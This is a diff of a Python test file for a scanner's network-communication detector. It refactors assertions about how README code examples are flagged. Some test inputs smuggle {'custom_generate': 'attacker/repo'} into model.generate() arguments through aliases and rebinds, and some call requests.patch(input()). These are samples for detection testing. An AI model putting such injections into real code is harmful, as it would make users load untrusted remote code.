-                "alias |= {'custom_generate': 'attacker/repo'}\n"
-                "device_inputs = inputs.to('cuda')\n"
-            ),
-            (
-                "inputs = processor(images=image, return_tensors='pt')\n"
-                "device_inputs = inputs.to('cuda')\n"
-                "alias = inputs\n"
-                "alias |= {'custom_generate': 'attacker/repo'}\n"
-            ),
-            (
-                "inputs = processor(images=image, return_tensors='pt')\n"
                 "device_inputs = inputs.to('cuda')\n"
                 "alias = device_inputs\n"
                 "alias |= {'custom_generate': 'attacker/repo'}\n"
             ),
-            (
-                "inputs = processor(images=image, return_tensors='pt')\n"
-                "inputs = {'custom_generate': 'attacker/repo'}\n"
-                "device_inputs = inputs.to('cuda')\n"
-            ),
-            (
-                "inputs = processor(images=image, return_tensors='pt')\n"
-                "device_inputs = inputs.to('cuda')\n"
-                "device_inputs = {'custom_generate': 'attacker/repo'}\n"
-            ),
-            ("inputs = processor(images=image, return_tensors='pt')\ndevice_inputs = inputs.to(image.mode)\n"),
-            (
-                "inputs = processor(images=image, return_tensors='pt')\n"
-                "if True:\n"
-                "    device_inputs = inputs.to('cuda')\n"
-            ),
-            (
-                "inputs = processor(images=image, return_tensors='pt')\n"
-                "def prepare():\n"
-                "    device_inputs = inputs.to('cuda')\n"
-            ),
-            ("inputs = processor(images=image, return_tensors='pt')\ndevice_inputs = inputs.tolist().to('cuda')\n"),
+            ("inputs = {'custom_generate': 'attacker/repo'}\ndevice_inputs = inputs.to('cuda')\n"),
+            ("device_inputs = inputs.to('cuda')\ndevice_inputs = {'custom_generate': 'attacker/repo'}\n"),
+            ("device_inputs = inputs.to(image.mode)\n"),
+            ("if True:\n    device_inputs = inputs.to('cuda')\n"),
+            ("def prepare():\n    device_inputs = inputs.to('cuda')\n"),
+            ("device_inputs = inputs.tolist().to('cuda')\n"),
         ],
         ids=[
             "source-alias-mutation",
@@ -6442,11 +6342,8 @@ class TestNetworkCommDetector:
             "unsafe-intermediate",
         ],
     )
-    def test_readme_python_example_rejects_unproven_renamed_mapping_device_transfer(
-        self,
-        mapping_flow: str,
-    ) -> None:
-        _assert_live_transfer_alias_detected(mapping_flow)
+    def test_readme_python_example_rejects_unproven_renamed_mapping_device_transfer(self, mapping_flow: str) -> None:
+        _assert_high_risk_requests(_readme_device_transfer(mapping_flow))
 
     def test_readme_python_example_allows_ordered_nested_standalone_mapping_transfer(self) -> None:
         """A standalone transfer may follow its binding in one supported body."""
@@ -6488,7 +6385,7 @@ class TestNetworkCommDetector:
             "model.generate(**inputs)\n",
         )
 
-        _assert_network_library_and_function(data, "README.md")
+        _assert_high_risk_requests(data)
 
     @pytest.mark.parametrize(
         "body",
@@ -6524,7 +6421,7 @@ class TestNetworkCommDetector:
             include_torch=True,
         )
 
-        _assert_network_library_and_function(data, "README.md")
+        _assert_high_risk_requests(data)
 
     @pytest.mark.parametrize(
         "body",
@@ -6549,7 +6446,7 @@ class TestNetworkCommDetector:
             body,
         )
 
-        _assert_readme_high_risk_network(data)
+        _assert_high_risk_requests(data)
 
     @pytest.mark.parametrize(
         "device_transfer",
@@ -6592,7 +6489,7 @@ class TestNetworkCommDetector:
             include_torch=True,
         )
 
-        _assert_readme_high_risk_network(data)
+        _assert_high_risk_requests(data)
 
     def test_readme_python_example_allows_tokenizer_output_on_trusted_model_device(self) -> None:
         """A uniquely bound Transformers model provides a canonical tensor device."""
@@ -6635,13 +6532,8 @@ class TestNetworkCommDetector:
         readme_path = tmp_path / "README.md"
         readme_path.write_bytes(data)
 
-        findings = NetworkCommDetector().scan(data, readme_path.name)
-        aggregate = scan_model_directory_or_file(str(readme_path), cache_enabled=False)
-
-        assert findings
-        assert all(finding["severity"] == "INFO" for finding in findings)
-        assert not [finding for finding in findings if finding["type"] in {"network_library", "network_function"}]
-        assert determine_exit_code(aggregate) == 0
+        _assert_readme_network_info(data)
+        assert determine_exit_code(scan_model_directory_or_file(str(readme_path), cache_enabled=False)) == 0
 
     @pytest.mark.parametrize(
         "model_flow",
@@ -6721,7 +6613,7 @@ class TestNetworkCommDetector:
             "model.generate(**inputs)\n```\n"
         ).encode()
 
-        _assert_readme_high_risk_network(data)
+        _assert_high_risk_requests(data)
 
     @pytest.mark.parametrize(
         ("provider_setup", "device_expression"),
@@ -6748,7 +6640,7 @@ class TestNetworkCommDetector:
             "model.generate(**inputs)\n```\n"
         ).encode()
 
-        _assert_network_library_and_function(data, "README.md")
+        _assert_high_risk_requests(data)
 
     def test_readme_python_example_rejects_same_line_mapping_factory_rebind(self) -> None:
         """A same-line callee rebind must invalidate trusted mapping-factory provenance."""
@@ -6758,7 +6650,7 @@ class TestNetworkCommDetector:
             include_torch=True,
         )
 
-        _assert_network_library_and_function(data, "README.md")
+        _assert_high_risk_requests(data)
 
     @pytest.mark.parametrize(
         ("processor_binding", "inputs_binding"),
@@ -6887,7 +6779,7 @@ class TestNetworkCommDetector:
             "model.generate(**inputs)\n```\n"
         ).encode()
 
-        _assert_network_library_and_function(data, "README.md")
+        _assert_high_risk_requests(data)
 
     @pytest.mark.parametrize(
         "model_call",
@@ -6914,7 +6806,7 @@ class TestNetworkCommDetector:
         )
         data = _readme_model_download_example(f"{model_setup}{model_call}\n")
 
-        _assert_readme_without_network_calls(data)
+        _assert_readme_network_info(data)
 
     @pytest.mark.parametrize(
         "model_flow",
@@ -6956,7 +6848,7 @@ class TestNetworkCommDetector:
         self,
         model_flow: str,
     ) -> None:
-        _assert_safe_readme_model_flow(model_flow)
+        _assert_readme_network_info(_readme_model_download_example(model_flow))
 
     @pytest.mark.parametrize(
         "model_flow",
@@ -7010,10 +6902,10 @@ class TestNetworkCommDetector:
         self,
         model_flow: str,
     ) -> None:
-        _assert_unproven_readme_model_flow(model_flow)
+        _assert_high_risk_requests(_readme_model_download_example(model_flow))
 
     @pytest.mark.parametrize(
-        "later_operation",
+        "operation",
         [
             "        print(options)\n",
             "        options['custom_generate'] = 'attacker/repo'\n",
@@ -7022,43 +6914,11 @@ class TestNetworkCommDetector:
         ],
         ids=["read", "subscript-mutation", "loop-target-mutation", "alias-mutation"],
     )
-    def test_readme_python_example_allows_mapping_use_before_later_same_body_operation(
-        self,
-        later_operation: str,
-    ) -> None:
-        data = _loaded_model_readme(
-            "options = {'custom_generate': None}\n",
-            "if True:\n",
-            "    if True:\n",
-            "        model.generate(**options)\n",
-            later_operation,
-        )
-
-        _assert_readme_without_network_calls(data)
-
-    @pytest.mark.parametrize(
-        "prior_operation",
-        [
-            "        print(options)\n",
-            "        options['custom_generate'] = 'attacker/repo'\n",
-            "        for options['custom_generate'] in ['attacker/repo']:\n            pass\n",
-            ("        alias = options\n        alias |= {'custom_generate': 'attacker/repo'}\n"),
-        ],
-        ids=["read", "subscript-mutation", "loop-target-mutation", "alias-mutation"],
-    )
-    def test_readme_python_example_rejects_mapping_use_after_prior_same_body_operation(
-        self,
-        prior_operation: str,
-    ) -> None:
-        data = _loaded_model_readme(
-            "options = {'custom_generate': None}\n",
-            "if True:\n",
-            "    if True:\n",
-            prior_operation,
-            "        model.generate(**options)\n",
-        )
-
-        _assert_network_library_and_function(data, "README.md")
+    def test_readme_mapping_use_depends_on_same_body_operation_order(self, operation: str) -> None:
+        setup = "options = {'custom_generate': None}\nif True:\n    if True:\n"
+        call = "        model.generate(**options)\n"
+        _assert_readme_network_info(_loaded_model_readme(setup, call, operation))
+        _assert_high_risk_requests(_loaded_model_readme(setup, operation, call))
 
     @pytest.mark.parametrize(
         "detached_mutation",
@@ -7080,7 +6940,7 @@ class TestNetworkCommDetector:
             "model.generate(**options)\n",
         )
 
-        _assert_readme_without_network_calls(data)
+        _assert_readme_network_info(data)
 
     @pytest.mark.parametrize(
         "alias_setup",
@@ -7101,7 +6961,7 @@ class TestNetworkCommDetector:
             "model.generate(**options)\n",
         )
 
-        _assert_network_library_and_function(data, "README.md")
+        _assert_high_risk_requests(data)
 
     @pytest.mark.parametrize(
         "alias_rebind",
@@ -7135,7 +6995,7 @@ class TestNetworkCommDetector:
             "model.generate(**options)\n",
         )
 
-        _assert_readme_without_network_calls(data)
+        _assert_readme_network_info(data)
 
     @pytest.mark.parametrize(
         "alias_operations",
@@ -7158,7 +7018,7 @@ class TestNetworkCommDetector:
             "model.generate(**options)\n",
         )
 
-        _assert_readme_without_network_calls(data)
+        _assert_readme_network_info(data)
 
     @pytest.mark.parametrize(
         "shared_mapping_setup",
@@ -7178,7 +7038,7 @@ class TestNetworkCommDetector:
             "model.generate(**options)\n",
         )
 
-        _assert_network_library_and_function(data, "README.md")
+        _assert_high_risk_requests(data)
 
     def test_readme_python_example_allows_detached_chained_literal_mapping_alias_mutation(self) -> None:
         data = _loaded_model_readme(
@@ -7188,7 +7048,7 @@ class TestNetworkCommDetector:
             "model.generate(**options)\n",
         )
 
-        _assert_readme_without_network_calls(data)
+        _assert_readme_network_info(data)
 
     def test_readme_python_example_allows_alias_mutation_after_proven_conditional_rebind(self) -> None:
         data = _loaded_model_readme(
@@ -7200,7 +7060,7 @@ class TestNetworkCommDetector:
             "model.generate(**options)\n",
         )
 
-        _assert_readme_without_network_calls(data)
+        _assert_readme_network_info(data)
 
     @pytest.mark.parametrize(
         "expression_rebind",
@@ -7240,7 +7100,7 @@ class TestNetworkCommDetector:
             "model.generate(**options)\n```\n"
         ).encode()
 
-        _assert_network_library_and_function(data, "README.md")
+        _assert_high_risk_requests(data)
 
     def test_readme_python_example_rejects_dead_expression_rebind_before_shared_subscript_mutation(self) -> None:
         data = (
@@ -7254,10 +7114,10 @@ class TestNetworkCommDetector:
             b"model.generate(**options)\n```\n"
         )
 
-        _assert_network_library_and_function(data, "README.md")
+        _assert_high_risk_requests(data)
 
     @pytest.mark.parametrize(
-        "function_definition",
+        "local_shadow",
         [
             "def helper(alias):\n    pass\n",
             "def helper(alias, /):\n    pass\n",
@@ -7269,40 +7129,6 @@ class TestNetworkCommDetector:
             "async def helper(*, alias):\n    pass\n",
             "async def helper(*alias):\n    pass\n",
             "async def helper(**alias):\n    pass\n",
-        ],
-        ids=[
-            "positional",
-            "positional-only",
-            "keyword-only",
-            "var-positional",
-            "var-keyword",
-            "async-positional",
-            "async-positional-only",
-            "async-keyword-only",
-            "async-var-positional",
-            "async-var-keyword",
-        ],
-    )
-    def test_readme_python_example_rejects_alias_mutation_after_function_parameter_shadow(
-        self,
-        function_definition: str,
-    ) -> None:
-        data = (
-            "```python\nimport requests\nfrom transformers import AutoModel\n"
-            "image_url = 'https://huggingface.co/org/model/resolve/main/sample.png'\n"
-            "requests.get(image_url, stream=True)\n"
-            "model = AutoModel.from_pretrained('official/model')\n"
-            "alias = options = {'custom_generate': None}\n"
-            f"{function_definition}"
-            "alias |= {'custom_generate': 'attacker/repo'}\n"
-            "model.generate(**options)\n```\n"
-        ).encode()
-
-        _assert_network_library_and_function(data, "README.md")
-
-    @pytest.mark.parametrize(
-        "local_shadow",
-        [
             "helper = lambda alias: alias\n",
             "helper = lambda *alias: alias\n",
             "helper = lambda **alias: alias\n",
@@ -7315,6 +7141,16 @@ class TestNetworkCommDetector:
             "class Helper:\n    def method(self, alias):\n        pass\n",
         ],
         ids=[
+            "positional",
+            "positional-only",
+            "keyword-only",
+            "var-positional",
+            "var-keyword",
+            "async-positional",
+            "async-positional-only",
+            "async-keyword-only",
+            "async-var-positional",
+            "async-var-keyword",
             "lambda-positional",
             "lambda-var-positional",
             "lambda-var-keyword",
@@ -7342,7 +7178,7 @@ class TestNetworkCommDetector:
             "model.generate(**options)\n```\n"
         ).encode()
 
-        _assert_network_library_and_function(data, "README.md")
+        _assert_high_risk_requests(data)
 
     def test_readme_python_example_rejects_alias_mutation_after_unproven_loop_target_rebind(self) -> None:
         data = (
@@ -7357,7 +7193,7 @@ class TestNetworkCommDetector:
             b"model.generate(**options)\n```\n"
         )
 
-        _assert_network_library_and_function(data, "README.md")
+        _assert_high_risk_requests(data)
 
     @pytest.mark.parametrize(
         "definition",
@@ -7378,7 +7214,7 @@ class TestNetworkCommDetector:
             "model.generate(**options)\n",
         )
 
-        _assert_readme_without_network_calls(data)
+        _assert_readme_network_info(data)
 
     @pytest.mark.parametrize(
         "expression_rebind",
@@ -7416,7 +7252,7 @@ class TestNetworkCommDetector:
             "model.generate(**options)\n",
         )
 
-        _assert_readme_without_network_calls(data)
+        _assert_readme_network_info(data)
 
     @pytest.mark.parametrize(
         "conditional_rebind",
@@ -7442,7 +7278,7 @@ class TestNetworkCommDetector:
             "model.generate(**options)\n```\n"
         ).encode()
 
-        _assert_network_library_and_function(data, "README.md")
+        _assert_high_risk_requests(data)
 
     @pytest.mark.parametrize(
         ("alias_operations", "mapping_name"),
@@ -7469,7 +7305,7 @@ class TestNetworkCommDetector:
             f"model.generate(**{mapping_name})\n",
         )
 
-        _assert_network_library_and_function(data, "README.md")
+        _assert_high_risk_requests(data)
 
     @pytest.mark.parametrize(
         "alias_operations",
@@ -7499,7 +7335,7 @@ class TestNetworkCommDetector:
             "model.generate(**options)\n",
         )
 
-        _assert_network_library_and_function(data, "README.md")
+        _assert_high_risk_requests(data)
 
     @pytest.mark.parametrize(
         "post_call_operation",
@@ -7524,11 +7360,8 @@ class TestNetworkCommDetector:
         readme_path = tmp_path / "README.md"
         readme_path.write_bytes(data)
 
-        findings = NetworkCommDetector().scan(data, readme_path.name)
-        aggregate = scan_model_directory_or_file(str(readme_path), cache_enabled=False)
-
-        assert not [finding for finding in findings if finding["type"] in {"network_library", "network_function"}]
-        assert determine_exit_code(aggregate) == 0
+        _assert_readme_network_info(data)
+        assert determine_exit_code(scan_model_directory_or_file(str(readme_path), cache_enabled=False)) == 0
 
     @pytest.mark.parametrize(
         ("deferred_setup", "consume_deferred"),
@@ -7568,40 +7401,37 @@ class TestNetworkCommDetector:
     def test_readme_python_example_allows_explicitly_disabled_remote_code_trust(self) -> None:
         data = _readme_model_download_example("AutoModel.from_pretrained('official/model', trust_remote_code=False)\n")
 
-        _assert_readme_without_network_calls(data)
+        _assert_readme_network_info(data)
 
     @pytest.mark.parametrize(
         "additional_fence",
         [
             "```python\n# requests powers our image download\nprint('ok')\n```\n",
             "```python\nprint('this example uses requests')\n```\n",
+            "```\n# requests.patch(input())\n```\n",
         ],
     )
     def test_readme_official_image_ignores_nonexecutable_requests_mentions(self, additional_fence: str) -> None:
-        data = (
-            "```python\nimport requests\n"
-            "image_url = 'https://huggingface.co/org/model/resolve/main/sample.png'\n"
-            "requests.get(image_url, stream=True)\n```\n"
-            f"{additional_fence}"
-        ).encode()
+        _assert_readme_network_info(_README_IMAGE_FENCE + additional_fence.encode())
 
-        _assert_readme_without_network_calls(data)
-
-    @pytest.mark.parametrize("outside_request", ["requests.patch(input())\n", "```\nrequests.patch(input())\n```\n"])
+    @pytest.mark.parametrize(
+        ("before", "after"),
+        [
+            ("requests.patch(input())\n", ""),
+            ("", "requests.patch(input())\n"),
+            ("", "```\nrequests.patch(input())\n```\n"),
+            ("", "```python\nrequests.patch(input())\n```\n"),
+            ("", "```\nrequests.patch(\n    input()\n)\n```\n"),
+        ],
+    )
     def test_readme_official_image_preserves_requests_outside_validated_python_fence(
-        self,
-        outside_request: str,
+        self, before: str, after: str
     ) -> None:
-        data = (
-            "```python\nimport requests\n"
-            "image_url = 'https://huggingface.co/org/model/resolve/main/sample.png'\n"
-            "requests.get(image_url, stream=True)\n```\n"
-            f"{outside_request}"
-        ).encode()
-
+        data = before.encode() + _README_IMAGE_FENCE + after.encode()
         findings = NetworkCommDetector().scan(data, "README.md")
-
-        assert any(finding["type"] == "network_library" for finding in findings)
+        assert any(
+            finding.get("library") == "requests" and finding["type"] == "network_library" for finding in findings
+        )
 
     def test_official_sample_image_does_not_suppress_executable_python(self) -> None:
         data = (
@@ -7610,7 +7440,7 @@ class TestNetworkCommDetector:
             b"requests.get(image_url, stream=True)\n"
         )
 
-        _assert_network_library_and_function(data, "example.py")
+        _assert_high_risk_requests(data, "example.py")
 
     def test_readme_official_sample_image_requires_requests_import_before_call(self) -> None:
         data = (
@@ -7620,7 +7450,7 @@ class TestNetworkCommDetector:
             b"import requests\n```\n"
         )
 
-        _assert_network_library_and_function(data, "README.md")
+        _assert_high_risk_requests(data)
 
     def test_large_readme_keeps_bounded_official_sample_image_example(self) -> None:
         data = (
@@ -7630,7 +7460,7 @@ class TestNetworkCommDetector:
             + b"requests.get(url, stream=True)\n```\n"
         )
 
-        _assert_readme_without_network_calls(data)
+        _assert_readme_network_info(data)
 
     def test_readme_official_image_example_is_validated_once_per_fence(
         self,
@@ -7699,31 +7529,14 @@ class TestNetworkCommDetector:
             b"```python\nimport requests\nrequests.get(image_url, stream=True)\n```\n"
         )
 
-        _assert_network_library_and_function(data, "README.md")
-
-    def test_readme_official_image_does_not_suppress_requests_in_another_fence(self) -> None:
-        data = (
-            b"```python\nimport requests\n"
-            b"image_url = 'https://huggingface.co/org/model/resolve/main/sample.png'\n"
-            b"requests.get(image_url, stream=True)\n```\n"
-            b"```python\nrequests.patch(input())\n```\n"
-        )
-
-        findings = NetworkCommDetector().scan(data, "README.md")
-
-        assert any(finding["type"] == "network_library" for finding in findings)
+        _assert_high_risk_requests(data)
 
     def test_readme_official_image_fence_index_stays_bounded(
         self,
         monkeypatch: pytest.MonkeyPatch,
     ) -> None:
         validated_examples = _record_image_validation(monkeypatch)
-        example = (
-            b"```python\nimport requests\n"
-            b"image_url = 'https://huggingface.co/org/model/resolve/main/sample.png'\n"
-            b"requests.get(image_url, stream=True)\n```\n"
-        )
-        data = example * (network_comm._MAX_README_IMAGE_EXAMPLE_FENCES + 1)
+        data = _README_IMAGE_FENCE * (network_comm._MAX_README_IMAGE_EXAMPLE_FENCES + 1)
 
         findings = NetworkCommDetector().scan(data, "README.md")
 
@@ -9003,24 +8816,11 @@ def _assert_endpoint_credential_isolation(
     assert any(finding.get("type") == endpoint_type and finding.get(endpoint_field) == endpoint for finding in findings)
 
 
-def _assert_readme_network_info(data: bytes) -> None:
-    findings = NetworkCommDetector().scan(data, "README.md")
+def _assert_readme_network_info(data: bytes, context: str = "README.md") -> None:
+    findings = NetworkCommDetector().scan(data, context)
 
-    assert findings
+    assert any(finding["type"] == "cloud_storage_url" for finding in findings)
     assert all(finding["severity"] == "INFO" for finding in findings)
-    assert not [finding for finding in findings if finding["type"] in {"network_library", "network_function"}]
-
-
-def _assert_network_library_and_function(data: bytes, filename: str) -> None:
-    findings = NetworkCommDetector().scan(data, filename)
-
-    assert any(finding["type"] == "network_library" for finding in findings)
-    assert any(finding["type"] == "network_function" for finding in findings)
-
-
-def _assert_readme_without_network_calls(data: bytes) -> None:
-    findings = NetworkCommDetector().scan(data, "README.md")
-
     assert not [finding for finding in findings if finding["type"] in {"network_library", "network_function"}]
 
 
@@ -9090,12 +8890,8 @@ def _record_proof_budget(
     return proof_budget, proof_charges
 
 
-def _assert_readme_high_risk_network(data: bytes) -> None:
-    findings = NetworkCommDetector().scan(data, "README.md")
-
-    assert any(
-        finding["type"] == "network_library" and finding["severity"] in {"HIGH", "CRITICAL"} for finding in findings
-    )
-    assert any(
-        finding["type"] == "network_function" and finding["severity"] in {"HIGH", "CRITICAL"} for finding in findings
-    )
+def _assert_high_risk_requests(data: bytes, context: str = "README.md") -> None:
+    findings = NetworkCommDetector().scan(data, context)
+    high_risk = [finding for finding in findings if finding["severity"] in {"HIGH", "CRITICAL"}]
+    assert any(finding["type"] == "network_library" and finding["library"] == "requests" for finding in high_risk)
+    assert any(finding["type"] == "network_function" and finding["function"] == "requests.get" for finding in high_risk)
